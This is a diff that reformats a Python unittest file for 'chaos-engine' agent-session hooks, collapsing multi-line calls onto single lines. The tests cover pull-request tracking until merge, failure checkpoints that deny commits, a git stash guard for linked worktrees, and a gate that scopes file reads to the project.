+                {"hook_event_name": "UserPromptSubmit", "cwd": str(root), "prompt": ("Dispatch this pull request as out of scope: " "https://github.com/ShaftHQ/example/pull/19"), "session_id": "oos-7797c", },
                 environment,
             )
             self.assertEqual(0, submitted.returncode, submitted.stdout + submitted.stderr)
             allow = root / ".chaos-engine-state" / "out-of-scope-pull-requests.json"
-            self.assertTrue(
-                allow.is_file(),
-                "a brief that also says out of scope must still record the pull request",
-            )
+            self.assertTrue(allow.is_file(), "a brief that also says out of scope must still record the pull request", )
             payload = json.loads(allow.read_text(encoding="utf-8"))
             entries = payload["pullRequests"]
-            self.assertTrue(
-                any(
-                    item.get("pullRequest") == 19 and item.get("repository") == "ShaftHQ/example"
-                    for item in entries
-                ),
-                entries,
-            )
+            self.assertTrue(any(item.get("pullRequest") == 19 and item.get("repository") == "ShaftHQ/example" for item in entries), entries, )
 
     def test_session_start_reports_reflection_controller_drift_only_when_files_differ(self):
         with tempfile.TemporaryDirectory() as temporary:
@@ -1950,30 +1217,12 @@ process.stderr.write(result.stderr || '');
             source.mkdir(parents=True)
             (installed / "reflection.py").write_text("same\n", encoding="utf-8")
             (source / "reflection.py").write_text("same\n", encoding="utf-8")
-            environment = {
-                **isolated_session_environment(),
-                "TMPDIR": temporary,
-                "TEMP": temporary,
-            }
-            matched = self.run_hook(
-                {
-                    "hook_event_name": "SessionStart",
-                    "cwd": str(root),
-                    "session_id": "drift-match",
-                },
-                environment,
-            )
+            environment = {**isolated_session_environment(), "TMPDIR": temporary, "TEMP": temporary, }
+            matched = self.run_hook({"hook_event_name": "SessionStart", "cwd": str(root), "session_id": "drift-match", }, environment, )
             self.assertEqual(0, matched.returncode)
             self.assertNotIn("Reflection controller drift", matched.stdout)
             (source / "reflection.py").write_text("other\n", encoding="utf-8")
-            drifted = self.run_hook(
-                {
-                    "hook_event_name": "SessionStart",
-                    "cwd": str(root),
-                    "session_id": "drift-differ",
-                },
-                environment,
-            )
+            drifted = self.run_hook({"hook_event_name": "SessionStart", "cwd": str(root), "session_id": "drift-differ", }, environment, )
             self.assertEqual(0, drifted.returncode)
             self.assertIn("Reflection controller drift", drifted.stdout)
             self.assertIn("chaos-engine/hooks/reflection.py", drifted.stdout)
@@ -1996,48 +1245,23 @@ process.stderr.write(result.stderr || '');
             (installed / "reflection.py").write_text("same\n", encoding="utf-8")
             (source / "reflection.py").write_text("same\n", encoding="utf-8")
             self.assertEqual("", module.reflection_controller_drift(root))
-            matched = module.format_health_report(
-                {"kind": "doctor", "status": "healthy", "commit": "abc", "components": {}}
-            )
+            matched = module.format_health_report({"kind": "doctor", "status": "healthy", "commit": "abc", "components": {}})
             self.assertNotIn("Reflection controller drift", matched)
             (source / "reflection.py").write_text("other\n", encoding="utf-8")
             note = module.reflection_controller_drift(root)
             self.assertIn("Reflection controller drift", note)
-            rendered = module.format_health_report(
-                {
-                    "kind": "doctor",
-                    "status": "healthy",
-                    "commit": "abc",
-                    "components": {},
-                    "reflectionControllerDrift": note,
-                }
-            )
+            rendered = module.format_health_report({"kind": "doctor", "status": "healthy", "commit": "abc", "components": {}, "reflectionControllerDrift": note, })
             self.assertIn("Reflection controller drift", rendered)
 
     def test_checkpoint_denial_names_the_executed_controller(self):
         with tempfile.TemporaryDirectory() as temporary:
             environment = {**os.environ, "TMPDIR": temporary, "TEMP": temporary}
             session = "name-the-controller"
-            failure = {
-                "hook_event_name": "PostToolUse",
-                "cwd": temporary,
-                "tool_name": "Bash",
-                "tool_input": {"command": "py -3 -m unittest focused"},
-                "tool_response": {"status": "failed", "exit_code": 1},
-                "session_id": session,
-            }
+            failure = {"hook_event_name": "PostToolUse", "cwd": temporary, "tool_name": "Bash", "tool_input": {"command": "py -3 -m unittest focused"}, "tool_response": {"status": "failed", "exit_code": 1}, "session_id": session, }
             self.run_hook(failure, environment)
             self.run_hook(failure, environment)
             self.run_hook(failure, environment)
-            denied = self.run_hook(
-                {
-                    "hook_event_name": "PreToolUse",
-                    "tool_name": "Bash",
-                    "tool_input": {"command": "git commit -m fix"},
-                    "session_id": session,
-                },
-                environment,
-            )
+            denied = self.run_hook({"hook_event_name": "PreToolUse", "tool_name": "Bash", "tool_input": {"command": "git commit -m fix"}, "session_id": session, }, environment, )
             controller = str((hooks_root(ROOT) / "reflection.py").resolve())
             self.assertEqual(2, denied.returncode)
             self.assertIn(controller, denied.stdout)
@@ -2053,11 +1277,7 @@ process.stderr.write(result.stderr || '');
                     "cwd": str(root),
                     "tool_name": "Bash",
                     "tool_input": {"command": "gh pr create --base main --title x --body y"},
-                    "tool_response": {
-                        "status": "success",
-                        "exit_code": 0,
-                        "stdout": "https://github.com/ShaftHQ/SHAFT_ENGINE/pull/6322\n",
-                    },
+                    "tool_response": {"status": "success", "exit_code": 0, "stdout": "https://github.com/ShaftHQ/SHAFT_ENGINE/pull/6322\n", },
                     "session_id": "pr-creator",
                 },
                 environment,
@@ -2068,26 +1288,11 @@ process.stderr.write(result.stderr || '');
             self.assertTrue(persisted["active"])
             session = "push-only"
             pushed = self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "cwd": str(root),
-                    "tool_name": "Bash",
-                    "tool_input": {"command": "git push -u origin HEAD"},
-                    "tool_response": {"status": "success", "exit_code": 0},
-                    "session_id": session,
-                },
+                {"hook_event_name": "PostToolUse", "cwd": str(root), "tool_name": "Bash", "tool_input": {"command": "git push -u origin HEAD"}, "tool_response": {"status": "success", "exit_code": 0}, "session_id": session, },
                 environment,
             )
             self.assertEqual(0, pushed.returncode)
-            stopped = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "cwd": str(root),
-                    "session_id": session,
-                    "stop_hook_active": True,
-                },
-                environment,
-            )
+            stopped = self.run_hook({"hook_event_name": "Stop", "cwd": str(root), "session_id": session, "stop_hook_active": True, }, environment, )
             self.assertEqual(2, stopped.returncode)
             self.assertIn("until merged", stopped.stderr.casefold() + stopped.stdout.casefold())
             payload = json.loads((stopped.stderr or stopped.stdout).strip().splitlines()[-1])
@@ -2097,59 +1302,26 @@ process.stderr.write(result.stderr || '');
                     "hook_event_name": "PostToolUse",
                     "cwd": str(root),
                     "tool_name": "Bash",
-                    "tool_input": {
-                        "command": "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r"
-                    },
+                    "tool_input": {"command": "py -3 scripts/agents/chaos_engine_cli.py delivery-status --manifest m --receipt-out r"},
                     "tool_response": {"status": "success", "exit_code": 0},
                     "session_id": session,
                 },
                 environment,
             )
             self.assertEqual(0, status.returncode)
-            still = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "cwd": str(root),
-                    "session_id": session,
-                    "stop_hook_active": True,
-                },
-                environment,
-            )
+            still = self.run_hook({"hook_event_name": "Stop", "cwd": str(root), "session_id": session, "stop_hook_active": True, }, environment, )
             self.assertIn("until merged", (still.stderr or still.stdout).casefold())
             grok_env = {**environment, "CHAOS_ENGINE_HOST": "grok"}
-            grok_stop = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "cwd": str(root),
-                    "session_id": "goal-open-pr-grok",
-                    "stop_hook_active": True,
-                },
-                grok_env,
-            )
+            grok_stop = self.run_hook({"hook_event_name": "Stop", "cwd": str(root), "session_id": "goal-open-pr-grok", "stop_hook_active": True, }, grok_env, )
             grok_payload = json.loads(grok_stop.stdout.strip().splitlines()[-1])
             self.assertEqual("block", grok_payload.get("decision"))
             self.assertIn("until merged", str(grok_payload.get("additionalContext", "")).casefold())
             merged = self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "cwd": str(root),
-                    "tool_name": "Bash",
-                    "tool_input": {"command": "gh pr merge 6322 --merge"},
-                    "tool_response": {"status": "success", "exit_code": 0},
-                    "session_id": session,
-                },
+                {"hook_event_name": "PostToolUse", "cwd": str(root), "tool_name": "Bash", "tool_input": {"command": "gh pr merge 6322 --merge"}, "tool_response": {"status": "success", "exit_code": 0}, "session_id": session, },
                 environment,
             )
             self.assertEqual(0, merged.returncode)
-            cleared = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "cwd": str(root),
-                    "session_id": session,
-                    "stop_hook_active": True,
-                },
-                environment,
-            )
+            cleared = self.run_hook({"hook_event_name": "Stop", "cwd": str(root), "session_id": session, "stop_hook_active": True, }, environment, )
             self.assertNotIn("until merged", (cleared.stdout + cleared.stderr).casefold())
             self.assertFalse((root / ".chaos-engine-state" / "open-pull-request.json").exists())
 
@@ -2167,11 +1339,7 @@ process.stderr.write(result.stderr || '');
                         "cwd": str(root),
                         "tool_name": "Bash",
                         "tool_input": {"command": "gh pr create --base main --title x --body y"},
-                        "tool_response": {
-                            "status": "success",
-                            "exit_code": 0,
-                            "stdout": f"https://github.com/ShaftHQ/SHAFT_ENGINE/pull/{number}\n",
-                        },
+                        "tool_response": {"status": "success", "exit_code": 0, "stdout": f"https://github.com/ShaftHQ/SHAFT_ENGINE/pull/{number}\n", },
                         "session_id": session,
                     },
                     environment,
@@ -2180,15 +1348,7 @@ process.stderr.write(result.stderr || '');
                 self.assertEqual(number, json.loads(mark.read_text(encoding="utf-8"))["pullRequest"])
 
             def stop_text(session: str) -> str:
-                stopped = self.run_hook(
-                    {
-                        "hook_event_name": "Stop",
-                        "cwd": str(root),
-                        "session_id": session,
-                        "stop_hook_active": True,
-                    },
-                    environment,
-                )
+                stopped = self.run_hook({"hook_event_name": "Stop", "cwd": str(root), "session_id": session, "stop_hook_active": True, }, environment, )
                 return (stopped.stdout + stopped.stderr).casefold()
 
             open_mark("obs-create")
@@ -2197,9 +1357,7 @@ process.stderr.write(result.stderr || '');
                     "hook_event_name": "PostToolUse",
                     "cwd": str(root),
                     "tool_name": "Bash",
-                    "tool_input": {
-                        "command": "python3 scripts/agents/watch_pr_checks.py --pr 1 --until-merged"
-                    },
+                    "tool_input": {"command": "python3 scripts/agents/watch_pr_checks.py --pr 1 --until-merged"},
                     "tool_response": {"status": "success", "exit_code": 0, "stdout": "MERGED\n"},
                     "session_id": "obs-mismatch",
                 },
@@ -2212,9 +1370,7 @@ process.stderr.write(result.stderr || '');
                     "hook_event_name": "PostToolUse",
                     "cwd": str(root),
                     "tool_name": "Bash",
-                    "tool_input": {
-                        "command": f"python3 scripts/agents/watch_pr_checks.py --pr {number} --until-merged"
-                    },
+                    "tool_input": {"command": f"python3 scripts/agents/watch_pr_checks.py --pr {number} --until-merged"},
                     "tool_response": {"status": "success", "exit_code": 0, "stdout": "MERGED\n"},
                     "session_id": "obs-watch",
                 },
@@ -2246,9 +1402,7 @@ process.stderr.write(result.stderr || '');
                     "hook_event_name": "PostToolUse",
                     "cwd": str(root),
                     "tool_name": "Bash",
-                    "tool_input": {
-                        "command": "python3 scripts/agents/watch_pr_checks.py --until-merged"
-                    },
+                    "tool_input": {"command": "python3 scripts/agents/watch_pr_checks.py --until-merged"},
                     "tool_response": {"status": "success", "exit_code": 0, "stdout": "MERGED\n"},
                     "session_id": "obs-unnamed",
                 },
@@ -2258,18 +1412,13 @@ process.stderr.write(result.stderr || '');
             self.assertTrue(mark.is_file())
             self.assertIn("until merged", stop_text("obs-unnamed-stop"))
 
-            mark.write_text(
-                json.dumps({"active": True, "state": "open"}, sort_keys=True),
-                encoding="utf-8",
-            )
+            mark.write_text(json.dumps({"active": True, "state": "open"}, sort_keys=True), encoding="utf-8", )
             numberless = self.run_hook(
                 {
                     "hook_event_name": "PostToolUse",
                     "cwd": str(root),
                     "tool_name": "Bash",
-                    "tool_input": {
-                        "command": "python3 scripts/agents/watch_pr_checks.py --pr 6401 --until-merged"
-                    },
+                    "tool_input": {"command": "python3 scripts/agents/watch_pr_checks.py --pr 6401 --until-merged"},
                     "tool_response": {"status": "success", "exit_code": 0, "stdout": "MERGED\n"},
                     "session_id": "obs-numberless",
                 },
@@ -2300,27 +1449,9 @@ process.stderr.write(result.stderr || '');
             session = "learn-reflection-only"
             with patch.dict(os.environ, environment):
                 token = reflection.record_session_start(session)
-                reflection.record_failure(
-                    session,
-                    phase="tool-outcome",
-                    target="flaky-command",
-                    failure_class="tool-failure",
-                    attempted=True,
-                )
-                reflection.record_failure(
-                    session,
-                    phase="tool-outcome",
-                    target="flaky-command",
-                    failure_class="tool-failure",
-                    attempted=True,
-                )
-                reflection.record_failure(
-                    session,
-                    phase="tool-outcome",
-                    target="flaky-command",
-                    failure_class="tool-failure",
-                    attempted=True,
-                )
+                reflection.record_failure(session, phase="tool-outcome", target="flaky-command", failure_class="tool-failure", attempted=True, )
+                reflection.record_failure(session, phase="tool-outcome", target="flaky-command", failure_class="tool-failure", attempted=True, )
+                reflection.record_failure(session, phase="tool-outcome", target="flaky-command", failure_class="tool-failure", attempted=True, )
                 checkpoint = reflection.pending_checkpoint(session)
                 self.assertIsNotNone(checkpoint)
                 receipt = {
@@ -2338,33 +1469,14 @@ process.stderr.write(result.stderr || '');
                 }
                 reflection.record_receipt(session, receipt, token)
             self.run_hook(
-                {
-                    "hook_event_name": "PostToolUse",
-                    "tool_name": "PowerShell",
-                    "tool_input": {
-                        "command": (
-                            "py -3 scripts/agents/chaos_engine_cli.py "
-                            "delivery-status --manifest m --receipt-out r"
-                        )
-                    },
-                    "session_id": session,
-                },
+                {"hook_event_name": "PostToolUse", "tool_name": "PowerShell", "tool_input": {"command": ("py -3 scripts/agents/chaos_engine_cli.py " "delivery-status --manifest m --receipt-out r")}, "session_id": session, },
                 environment,
             )
-            stopped = self.run_hook(
-                {
-                    "hook_event_name": "Stop",
-                    "session_id": session,
-                    "stop_hook_active": False,
-                },
-                environment,
-            )
+            stopped = self.run_hook({"hook_event_name": "Stop", "session_id": session, "stop_hook_active": False, }, environment, )
             self.assertNotEqual(0, stopped.returncode)
             payload = self._hook_decision_payload(stopped)
             self.assertEqual("block", payload.get("decision"))
-            self.assertTrue(
-                str(payload.get("reason", "")).casefold().startswith("learning session:")
-            )
+            self.assertTrue(str(payload.get("reason", "")).casefold().startswith("learning session:"))
 
 
 class LinkedWorktreeStashGuardTest(unittest.TestCase):
@@ -2385,19 +1497,13 @@ class LinkedWorktreeStashGuardTest(unittest.TestCase):
         main = root / "main"
         main.mkdir()
         self._git("init", "-q", cwd=main)
-        self._git("-c", "user.name=t", "-c", "user.email=t@example.invalid",
-                  "commit", "-q", "--allow-empty", "-m", "init", cwd=main)
+        self._git("-c", "user.name=t", "-c", "user.email=t@example.invalid", "commit", "-q", "--allow-empty", "-m", "init", cwd=main)
         return main
 
     def _hook(self, command: str, cwd: Path):
         return subprocess.run(  # nosec B603 - fixed interpreter and hook.
             [sys.executable, str(HOOK)],
-            input=json.dumps({
-                "hook_event_name": "PreToolUse",
-                "tool_name": "Bash",
-                "cwd": str(cwd),
-                "tool_input": {"command": command},
-            }),
+            input=json.dumps({"hook_event_name": "PreToolUse", "tool_name": "Bash", "cwd": str(cwd), "tool_input": {"command": command}, }),
             capture_output=True, text=True, check=False, cwd=cwd,
         )
 
@@ -2407,10 +1513,7 @@ class LinkedWorktreeStashGuardTest(unittest.TestCase):
             linked = Path(temporary) / "linked"
             self._git("worktree", "add", "-q", "--detach", str(linked), cwd=main)
             for cwd in (linked, main):
-                for command in (
-                    "git stash", "git stash pop", "git stash push -m wip",
-                    "git -C . stash apply", "cd x && git stash drop", "git stash save wip",
-                ):
+                for command in ("git stash", "git stash pop", "git stash push -m wip", "git -C . stash apply", "cd x && git stash drop", "git stash save wip", ):
                     with self.subTest(cwd=cwd.name, command=command):
                         result = self._hook(command, cwd)
                         self.assertEqual(2, result.returncode, result.stdout + result.stderr)
@@ -2446,18 +1549,14 @@ class TokenEconomyWave2HookParityTest(unittest.TestCase):
     def test_retrieve_gate_scopes_project_reads_on_every_host(self):
 
         with open(os.devnull, "w", encoding="utf-8") as sink:
-            result = unittest.TextTestRunner(stream=sink, verbosity=0).run(
-                unittest.defaultTestLoader.loadTestsFromTestCase(RetrieveGateScopeTest)
-            )
+            result = unittest.TextTestRunner(stream=sink, verbosity=0).run(unittest.defaultTestLoader.loadTestsFromTestCase(RetrieveGateScopeTest))
         self.assertTrue(result.wasSuccessful(), result.failures + result.errors)
 
     def test_every_emitted_locator_is_allowed_on_every_host(self):
         from tests.scripts.test_ce_guard_reachability import GuardReachabilityTest
 
         with open(os.devnull, "w", encoding="utf-8") as sink:
-            result = unittest.TextTestRunner(stream=sink, verbosity=0).run(
-                unittest.defaultTestLoader.loadTestsFromTestCase(GuardReachabilityTest)
-            )
+            result = unittest.TextTestRunner(stream=sink, verbosity=0).run(unittest.defaultTestLoader.loadTestsFromTestCase(GuardReachabilityTest))
         self.assertTrue(result.wasSuccessful(), result.failures + result.errors)
 
 
@@ -2466,10 +1565,7 @@ class RetrieveGateScopeTest(unittest.TestCase):
     def setUpClass(cls):
         cls._tmp = tempfile.TemporaryDirectory()
         cls.project = build_installed_project(Path(cls._tmp.name) / "adopter")
-        cls.gate = load_module(
-            "ce_retrieve_gate_scope",
-            cls.project / ".chaos-engine/hooks/retrieve_justification.py",
-        )
+        cls.gate = load_module("ce_retrieve_gate_scope", cls.project / ".chaos-engine/hooks/retrieve_justification.py", )
         (cls.project / "docs").mkdir(exist_ok=True)
         (cls.project / "docs" / "a.md").write_text("x\n", encoding="utf-8")
 
@@ -2482,28 +1578,14 @@ class RetrieveGateScopeTest(unittest.TestCase):
         for host in parity_hosts():
             event = READ_EVENTS.get(host, {"hook_event_name": "PreToolUse", "tool_name": "Read"})
             with self.subTest(host=host):
-                reason = self.gate.file_read_block_reason(
-                    project=self.project,
-                    event_name="PreToolUse",
-                    tool_name="Bash",
-                    tool_input={"command": command},
-                    commands=(command,),
-                    session_id=host,
-                )
+                reason = self.gate.file_read_block_reason(project=self.project, event_name="PreToolUse", tool_name="Bash", tool_input={"command": command}, commands=(command,), session_id=host, )
                 self.assertIsNotNone(reason)
 
     def test_outside_tree_read_is_not_a_project_read(self):
         outside = Path(self._tmp.name) / "elsewhere.txt"
         outside.write_text("y\n", encoding="utf-8")
         command = f"cat {outside}"
-        reason = self.gate.file_read_block_reason(
-            project=self.project,
-            event_name="PreToolUse",
-            tool_name="Bash",
-            tool_input={"command": command},
-            commands=(command,),
-            session_id="outside",
-        )
+        reason = self.gate.file_read_block_reason(project=self.project, event_name="PreToolUse", tool_name="Bash", tool_input={"command": command}, commands=(command,), session_id="outside", )
         self.assertIsNone(reason)
 
     def test_harness_index_file_is_exempt(self):
@@ -2512,14 +1594,7 @@ class RetrieveGateScopeTest(unittest.TestCase):
         if not path.is_file():
             path = SOURCE / relative
         command = f"cat {path}"
-        reason = self.gate.file_read_block_reason(
-            project=self.project,
-            event_name="PreToolUse",
-            tool_name="Bash",
-            tool_input={"command": command},
-            commands=(command,),
-            session_id="index",
-        )
+        reason = self.gate.file_read_block_reason(project=self.project, event_name="PreToolUse", tool_name="Bash", tool_input={"command": command}, commands=(command,), session_id="index", )
         self.assertIsNone(reason)
 
 
